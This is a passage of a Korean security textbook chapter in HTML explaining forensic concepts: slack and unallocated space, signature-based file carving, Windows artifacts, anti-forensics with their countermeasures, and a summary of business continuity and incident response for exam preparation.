+<p>파일을 지우면 파일 시스템은 보통 디렉터리 항목과 할당 표시만 지우고 데이터 블록은 그대로 둔다. 다른 파일이 그 자리를 덮어쓰기 전까지 내용이 남아 있다. 파일 시스템이 아무 파일에도 할당하지 않은 영역을 <strong>미할당 영역</strong>(Unallocated Space)이라 하고, 파일에 할당된 마지막 클러스터에서 파일 끝 이후의 남는 공간을 <strong>슬랙 공간</strong>(Slack Space)이라 한다.</p>
+
+<figure class="fig">
+<svg viewBox="0 0 720 280" role="img" aria-labelledby="f33t" xmlns="http://www.w3.org/2000/svg"><title id="f33t">10000바이트 파일의 슬랙 공간 계산</title><defs></defs>
+<text x="360" y="20" class="t-c t-b">클러스터 4,096B(섹터 512B × 8), 파일 크기 10,000B → 클러스터 3개(12,288B) 할당</text>
+<rect x="20" y="40" width="200" height="50" rx="4" class="bx-plain"/><text x="120" y="62" class="t-c">클러스터 1</text><text x="120" y="80" class="t-c t-s">0 ~ 4,095 (파일)</text>
+<rect x="230" y="40" width="200" height="50" rx="4" class="bx-plain"/><text x="330" y="62" class="t-c">클러스터 2</text><text x="330" y="80" class="t-c t-s">4,096 ~ 8,191 (파일)</text>
+<rect x="440" y="40" width="260" height="50" rx="4" class="bx"/><text x="570" y="62" class="t-c">클러스터 3</text><text x="570" y="80" class="t-c t-s">8,192 ~ 12,287</text>
+<path d="M570 90 V110" class="ln-thin"/>
+<text x="360" y="130" class="t-c t-b">클러스터 3을 섹터 8개로 펼치면</text>
+<rect x="40" y="145" width="80" height="40" rx="3" class="bx-plain"/><rect x="120" y="145" width="80" height="40" rx="3" class="bx-plain"/><rect x="200" y="145" width="80" height="40" rx="3" class="bx-plain"/>
+<rect x="280" y="145" width="80" height="40" rx="3" class="bx-plain"/>
+<rect x="322" y="145" width="38" height="40" class="bx-key"/>
+<rect x="360" y="145" width="80" height="40" rx="3" class="bx-cipher"/><rect x="440" y="145" width="80" height="40" rx="3" class="bx-cipher"/><rect x="520" y="145" width="80" height="40" rx="3" class="bx-cipher"/><rect x="600" y="145" width="80" height="40" rx="3" class="bx-cipher"/>
+<text x="180" y="204" class="t-c t-s">파일 나머지 1,808B(섹터 4개에 걸침)</text>
+<text x="520" y="204" class="t-c t-s">드라이브 슬랙 2,048B(섹터 4개)</text>
+<path d="M341 185 V214" class="ln-thin"/><text x="341" y="230" class="t-c t-s">램 슬랙 240B</text>
+<text x="360" y="252" class="t-c t-s">10,000 − 8,192 = 1,808 → 섹터 4개(2,048B)에 걸침 → 램 슬랙 2,048 − 1,808 = 240, 드라이브 슬랙 4,096 − 2,048 = 2,048</text>
+<text x="360" y="272" class="t-c t-s">전체 슬랙 = 240 + 2,048 = 2,288 = 12,288 − 10,000 (검산 일치)</text>
+</svg>
+<figcaption><b>그림 28-33</b> 슬랙 공간 계산 예. 마지막 섹터의 남는 부분이 램 슬랙(RAM Slack), 사용하지 않은 나머지 섹터가 드라이브 슬랙(Drive Slack)이다. 드라이브 슬랙에는 이전에 그 자리에 있던 파일의 내용이 남아 있을 수 있다.</figcaption>
+</figure>
+
+<p>램 슬랙이라는 이름은 옛 운영체제가 섹터의 남는 부분을 메모리 버퍼에 있던 임의의 내용으로 채워 썼던 데서 왔다. 현대 운영체제는 보통 이 부분을 0으로 채운다. 드라이브 슬랙은 운영체제가 쓰지 않은 섹터이므로 그 자리에 있던 이전 파일의 조각이 그대로 남는다. 공격자가 데이터를 일부러 슬랙에 숨기는 기법도 있다.</p>
+
+<h3>파일 카빙</h3>
+
+<p><strong>파일 카빙</strong>(File Carving)은 파일 시스템의 메타데이터(디렉터리, 할당 정보)에 의존하지 않고, 미할당 영역 같은 원시 데이터에서 파일 형식 고유의 시작·끝 표식(시그니처, Signature)을 찾아 파일을 잘라 내 복구하는 기법이다. carve는 "조각하다, 잘라 내다"라는 뜻이다. 파일 시스템이 포맷되거나 손상되어 메타데이터가 없을 때도 쓸 수 있다.</p>
+
+<figure class="fig">
+<svg viewBox="0 0 720 250" role="img" aria-labelledby="f34t" xmlns="http://www.w3.org/2000/svg"><title id="f34t">시그니처로 JPEG을 잘라 내는 파일 카빙</title><defs><marker id="a28-34" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker></defs>
+<text x="20" y="28" class="t-b">미할당 영역의 바이트(16진수)</text>
+<rect x="20" y="40" width="680" height="40" rx="4" class="bx"/>
+<text x="30" y="65" class="t-m t-s">00 00 00 …</text>
+<rect x="120" y="44" width="110" height="32" rx="3" class="bx-key"/><text x="175" y="65" class="t-c t-m t-s">FF D8 FF E0</text>
+<text x="240" y="65" class="t-m t-s">00 10 4A 46 49 46 … (이미지 데이터) …</text>
+<rect x="540" y="44" width="70" height="32" rx="3" class="bx-key"/><text x="575" y="65" class="t-c t-m t-s">FF D9</text>
+<text x="620" y="65" class="t-m t-s">00 00 …</text>
+<path d="M175 80 V110 H260" class="ln" marker-end="url(#a28-34)"/><path d="M575 80 V110 H470" class="ln" marker-end="url(#a28-34)"/>
+<rect x="260" y="95" width="210" height="34" rx="6" class="bx-proc"/><text x="365" y="117" class="t-c">이 사이를 잘라 .jpg로 저장</text>
+<text x="20" y="160" class="t-b">자주 쓰는 시그니처(헤더)</text>
+<text x="20" y="184" class="t-m t-s">JPEG  FF D8 FF   (끝 FF D9)</text><text x="370" y="184" class="t-m t-s">PNG   89 50 4E 47 0D 0A 1A 0A</text>
+<text x="20" y="206" class="t-m t-s">PDF   25 50 44 46  "%PDF"</text><text x="370" y="206" class="t-m t-s">ZIP·DOCX·XLSX  50 4B 03 04  "PK"</text>
+<text x="20" y="228" class="t-m t-s">EXE   4D 5A  "MZ"</text><text x="370" y="228" class="t-m t-s">ELF   7F 45 4C 46  "\x7FELF"</text>
+</svg>
+<figcaption><b>그림 28-34</b> 시그니처 기반 카빙. 파일이 연속된 자리에 저장돼 있을 때 잘 동작하고, 조각나 흩어진 파일(단편화, Fragmentation)은 이 방법만으로 온전히 복구하기 어렵다.</figcaption>
+</figure>
+
+<p>같은 시그니처는 <strong>확장자 위조</strong>를 찾는 데도 쓴다. <code>report.jpg</code>라는 파일의 첫 두 바이트가 <code>4D 5A</code>(MZ)라면 이미지가 아니라 윈도우 실행 파일이다. 웹셸 사고에서 이미지로 위장한 스크립트를 찾을 때도 같은 원리를 쓴다.</p>
+
+<h3>윈도우 주요 아티팩트</h3>
+
+<p><strong>아티팩트</strong>(Artifact)는 운영체제와 응용 프로그램이 동작하면서 남기는 사용 흔적이다. 사용자가 일부러 남긴 것이 아니므로 지우기를 잊는 경우가 많다. 상세 구조는 SECTION 14(윈도우 이벤트 로그·레지스트리)와 연결된다.</p>
+
+<figure class="fig">
+<svg viewBox="0 0 720 300" role="img" aria-labelledby="f35t" xmlns="http://www.w3.org/2000/svg"><title id="f35t">윈도우 아티팩트가 답하는 질문</title><defs></defs>
+<rect x="260" y="125" width="200" height="50" rx="25" class="bx-key"/><text x="360" y="155" class="t-c t-b">윈도우 시스템</text>
+<rect x="10" y="10" width="220" height="70" rx="6" class="bx-plain"/><text x="120" y="32" class="t-c t-b">무엇이 실행됐나</text><text x="120" y="52" class="t-c t-s">프리페치(.pf), 레지스트리</text><text x="120" y="70" class="t-c t-s">UserAssist, 서비스 등록</text>
+<rect x="250" y="10" width="220" height="70" rx="6" class="bx-plain"/><text x="360" y="32" class="t-c t-b">누가 로그인했나</text><text x="360" y="52" class="t-c t-s">보안 이벤트 로그</text><text x="360" y="70" class="t-c t-s">4624 성공 · 4625 실패</text>
+<rect x="490" y="10" width="220" height="70" rx="6" class="bx-plain"/><text x="600" y="32" class="t-c t-b">어떤 파일을 열었나</text><text x="600" y="52" class="t-c t-s">LNK 바로가기, 점프 목록</text><text x="600" y="70" class="t-c t-s">최근 문서 레지스트리</text>
+<rect x="10" y="220" width="220" height="70" rx="6" class="bx-plain"/><text x="120" y="242" class="t-c t-b">무엇을 지웠나</text><text x="120" y="262" class="t-c t-s">휴지통 $I(정보)·$R(내용)</text><text x="120" y="280" class="t-c t-s">$MFT 삭제 레코드</text>
+<rect x="250" y="220" width="220" height="70" rx="6" class="bx-plain"/><text x="360" y="242" class="t-c t-b">무엇을 꽂았나</text><text x="360" y="262" class="t-c t-s">USB 장치 레지스트리</text><text x="360" y="280" class="t-c t-s">(USBSTOR 등)</text>
+<rect x="490" y="220" width="220" height="70" rx="6" class="bx-plain"/><text x="600" y="242" class="t-c t-b">어디에 접속했나</text><text x="600" y="262" class="t-c t-s">브라우저 기록·캐시</text><text x="600" y="280" class="t-c t-s">원격 데스크톱 연결 기록</text>
+<path d="M120 80 L300 128 M360 80 V125 M600 80 L420 128 M120 220 L300 172 M360 220 V175 M600 220 L420 172" class="ln-thin"/>
+</svg>
+<figcaption><b>그림 28-35</b> 윈도우 아티팩트를 질문별로 묶은 지도. 하나의 아티팩트만으로 결론 내리지 않고 둘 이상이 같은 이야기를 하는지 확인한다.</figcaption>
+</figure>
+
+<div class="tbl-wrap">
+<table>
+<thead><tr><th>아티팩트</th><th>위치·형태</th><th>알 수 있는 것</th></tr></thead>
+<tbody>
+<tr><th>프리페치(Prefetch)</th><td><code>C:\Windows\Prefetch\프로그램명-해시.pf</code></td><td>실행된 프로그램, 실행 횟수, 마지막 실행 시각. 실행 속도를 높이려는 기능이 실행 흔적이 된다. 서버 운영체제 등에서는 꺼져 있을 수 있다</td></tr>
+<tr><th>이벤트 로그</th><td><code>C:\Windows\System32\winevt\Logs\*.evtx</code></td><td>4624 로그온 성공, 4625 로그온 실패, 4720 계정 생성, 1102 보안 감사 로그(Audit Log) 삭제, 7045 서비스 설치(시스템 로그)</td></tr>
+<tr><th>레지스트리</th><td>SAM(Security Account Manager), SYSTEM, SOFTWARE, NTUSER.DAT 하이브</td><td>자동 실행 항목(Run 키), 연결된 USB, 최근 문서, 사용자 계정 정보</td></tr>
+<tr><th>$MFT</th><td>NTFS 볼륨 루트의 마스터 파일 테이블(MFT, Master File Table)</td><td>모든 파일의 이름·크기·MACB, 삭제 표시된 레코드</td></tr>
+<tr><th>휴지통</th><td><code>$Recycle.Bin\사용자SID\</code></td><td>$I 파일: 원래 경로·삭제 시각·크기, $R 파일: 실제 내용</td></tr>
+<tr><th>LNK·점프 목록(Jump List)</th><td>사용자 프로필의 Recent 폴더</td><td>열었던 파일의 원래 경로(USB·네트워크 드라이브 포함), 시각</td></tr>
+<tr><th>볼륨 섀도 복사본(Volume Shadow Copy)</th><td>시스템 복원 지점</td><td>과거 시점의 파일·레지스트리. 랜섬웨어가 먼저 지우려는 대상이다</td></tr>
+</tbody>
+</table>
+</div>
+
+<h3>안티 포렌식</h3>
+
+<p><strong>안티 포렌식</strong>(Anti-Forensics)은 포렌식 조사를 방해하거나 증거를 없애·숨기·위조하려는 기법이다.</p>
+
+<table>
+<thead><tr><th>기법</th><th>예</th><th>대응</th></tr></thead>
+<tbody>
+<tr><th>데이터 완전 삭제(와이핑)</th><td>삭제 영역을 여러 번 덮어쓰기</td><td>와이핑 도구 실행 흔적(프리페치·이벤트)으로 의도를 입증</td></tr>
+<tr><th>타임스탬프 조작</th><td>touch, 타임스톰핑 도구</td><td>ctime·$FILE_NAME·저널·로그와 교차 비교</td></tr>
+<tr><th>로그 삭제·변조</th><td>이벤트 로그 지우기, wtmp 편집</td><td>삭제 이벤트(1102) 자체가 증거, 원격 로그 서버 사본(SECTION 17)</td></tr>
+<tr><th>암호화·은닉</th><td>암호 컨테이너, 스테가노그래피(Steganography), 슬랙에 숨기기</td><td>메모리에서 키 확보, 엔트로피(Entropy, 데이터의 무작위성 정도)·시그니처 분석</td></tr>
+<tr><th>파일 없는 공격</th><td>메모리에만 상주하는 악성코드</td><td>메모리 포렌식, EDR 행위 기록</td></tr>
+</tbody>
+</table>
+
+<div class="trap"><strong>시험 함정</strong>
+<ul>
+<li>리눅스의 <strong>ctime은 생성 시각이 아니다</strong>. inode 변경 시각이다. "ctime = creation time"은 틀린 설명이다.</li>
+<li>슬랙 공간은 "할당된 클러스터 안의 남는 공간", 미할당 영역은 "어느 파일에도 할당되지 않은 공간"이다. 둘을 바꿔 묻는다.</li>
+<li>파일 카빙은 <strong>파일 시스템 메타데이터 없이</strong> 시그니처로 복구한다. "카빙은 MFT의 삭제 레코드를 이용한다"는 틀리다.</li>
+<li>로그를 지운 행위 자체도 로그(윈도우 보안 로그 1102)를 남긴다. 로그가 텅 빈 것도 증거다.</li>
+</ul>
+</div>
+
+<!-- ====================================================== 15 -->
+<h2 id="s15">15. 한눈에 정리</h2>
+
+<figure class="fig">
+<svg viewBox="0 0 720 316" role="img" aria-labelledby="f36t" xmlns="http://www.w3.org/2000/svg"><title id="f36t">업무 연속성과 침해사고 대응 전체 지도</title><defs><marker id="a28-36" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker></defs>
+<rect x="10" y="10" width="340" height="280" rx="8" class="bx-note"/>
+<text x="180" y="34" class="t-c t-b">업무 연속성(가용성 회복)</text>
+<rect x="30" y="50" width="300" height="34" rx="5" class="bx-key"/><text x="180" y="72" class="t-c t-s">범위 → BIA → 전략 → 계획 → 테스트·유지</text>
+<rect x="30" y="94" width="300" height="34" rx="5" class="bx-plain"/><text x="180" y="116" class="t-c t-s">MTD ≥ RTO + WRT · RPO = 데이터 손실 폭</text>
+<rect x="30" y="138" width="300" height="34" rx="5" class="bx-proc"/><text x="180" y="160" class="t-c t-s">미러 &lt; 핫 &lt; 웜 &lt; 콜드 (복구 시간)</text>
+<rect x="30" y="182" width="300" height="34" rx="5" class="bx-proc"/><text x="180" y="204" class="t-c t-s">전체·증분·차등, 3-2-1, RAID, 복제</text>
+<rect x="30" y="226" width="300" height="34" rx="5" class="bx-plain"/><text x="180" y="248" class="t-c t-s">체크리스트 → 워크스루 → 시뮬 → 병행 → 완전 중단</text>
+<rect x="370" y="10" width="340" height="280" rx="8" class="bx-note"/>
+<text x="540" y="34" class="t-c t-b">침해사고 대응·포렌식(원인 규명)</text>
+<rect x="390" y="50" width="300" height="34" rx="5" class="bx-key"/><text x="540" y="72" class="t-c t-s">이벤트 → 경보 → 사고, SOC·CSIRT</text>
+<rect x="390" y="94" width="300" height="34" rx="5" class="bx-plain"/><text x="540" y="116" class="t-c t-s">준비 → 탐지·분석 → 격리·근절·복구 → 교훈</text>
+<rect x="390" y="138" width="300" height="34" rx="5" class="bx-proc"/><text x="540" y="160" class="t-c t-s">정당성·재현성·신속성·연계 보관성·무결성</text>
+<rect x="390" y="182" width="300" height="34" rx="5" class="bx-proc"/><text x="540" y="204" class="t-c t-s">휘발성 순서: 메모리 → 임시 → 디스크 → 백업</text>
+<rect x="390" y="226" width="300" height="34" rx="5" class="bx-plain"/><text x="540" y="248" class="t-c t-s">이미징+해시, MAC 시각, 슬랙, 카빙</text>
+<path d="M350 150 H368" class="ln" marker-end="url(#a28-36)"/><path d="M370 170 H352" class="ln" marker-end="url(#a28-36)"/>
+<text x="360" y="308" class="t-c t-s">사고가 업무 중단으로 커지면 BCP 발동</text>
+</svg>
+<figcaption><b>그림 28-36</b> 이 장 전체의 지도. 왼쪽은 "얼마나 빨리 되살리나", 오른쪽은 "무슨 일이 있었고 어떻게 다시 막나"다.</figcaption>
+</figure>
+
+<div class="key"><strong>핵심 정리</strong>
+<ul>
+<li><strong>BCM ⊃ BCP ⊃ DRP</strong>. BCP는 업무 전체의 연속성, DRP는 IT 시스템·데이터 복구. 최우선은 인명 안전.</li>
+<li><strong>BCP 5단계</strong>: 범위 설정·기획(경영진 지원) → BIA → 복구 전략 개발 → 복구 계획 수립 → 테스트·유지보수.</li>
+<li><strong>BIA</strong>: 원인·확률과 무관하게 중단 영향(재무·비재무)을 평가해 MTD·RTO·RPO와 우선순위를 정한다. 위험 평가와 다르다.</li>
+<li><strong>RTO</strong> = 멈춰도 되는 최대 시간(대기 설비로 줄임), <strong>RPO</strong> = 잃어도 되는 데이터의 시간 폭(백업 주기·복제로 줄임), <strong>RTO + WRT ≤ MTD</strong>(교재에 따라 MTD = RTO + WRT). 백업 주기가 곧 보장 RPO.</li>
+<li><strong>가용성</strong> = MTBF ÷ (MTBF + MTTR). 직렬은 곱, 병렬은 1 − 모두 고장 날 확률. 99.9% ≈ 연 8.76시간, 99.99% ≈ 52.6분.</li>
+<li><strong>복구 사이트</strong>: 미러(동시 가동, 즉시) → 핫(대기, 수 시간) → 웜(일부 장비, 수일~수주) → 콜드(공간·전원만, 수주 이상). 상호 지원 협정은 싸지만 보안·호환·강제력이 약하다. 이전은 중요 업무부터, 복귀는 덜 중요한 업무부터.</li>
+<li><strong>백업</strong>: 증분 = 직전 백업 이후(복원: 전체 + 증분 전부), 차등 = 마지막 전체 이후(복원: 전체 + 마지막 차등). 아카이브 비트: 전체·증분은 지움, 차등은 유지. 3-2-1 + 오프라인 사본. RAID·복제·스냅샷은 백업이 아니다.</li>
+<li><strong>RAID</strong>: 0 스트라이핑(내결함성 없음), 1 미러링, 5 분산 패리티(n−1, 1개 고장), 6 이중 패리티(n−2, 2개 고장), 10 미러+스트라이핑. 패리티는 XOR.</li>
+<li><strong>테스트</strong>: 체크리스트 → 구조적 워크스루(탁상) → 시뮬레이션 → 병행(주 사이트 계속 운영) → 완전 중단(주 사이트 정지).</li>
+<li><strong>침해사고 대응 7단계</strong>: 사고 전 준비 → 사고 탐지 → 초기 대응 → 대응 전략 체계화 → 사고 조사(수집·분석) → 보고서 작성 → 해결. <strong>NIST SP 800-61 Rev.2</strong>: 준비 → 탐지·분석 → 격리·근절·복구 → 사고 후 활동. 격리 → 근절 → 복구 순서, root 탈취는 재설치, 깨끗한 시점의 백업.</li>
+<li><strong>포렌식 5원칙</strong>: 정당성(적법 수집, 독수독과), 재현성, 신속성, 연계 보관성(= 절차 연속성, 인수인계 기록), 무결성(해시). 정당성·재현성·신속성의 영문은 국내 대역어.</li>
+<li><strong>휘발성 순서</strong>: 레지스터·캐시 → 라우팅·ARP·프로세스·메모리 → 임시 파일 → 디스크 → 원격 로그 → 물리 구성 → 백업 매체. 라이브 수집은 신뢰 바이너리로, 결과는 외부 매체로.</li>
+<li><strong>획득</strong>: 쓰기 방지 → 비트 단위 이미징 → 원본·이미지 해시 일치 확인 → 사본으로 분석.</li>
+<li><strong>분석</strong>: MAC 시각(리눅스 ctime = inode 변경, 생성 아님), 타임스톰핑은 ctime·$FILE_NAME과 비교, 슬랙(할당 클러스터의 남는 공간)과 미할당 영역, 카빙(시그니처, 메타데이터 불필요), 윈도우 아티팩트(프리페치, 이벤트 4624·4625·1102, 레지스트리, 휴지통 $I·$R).</li>
+</ul>
+</div>
+
+</body>
+</html>
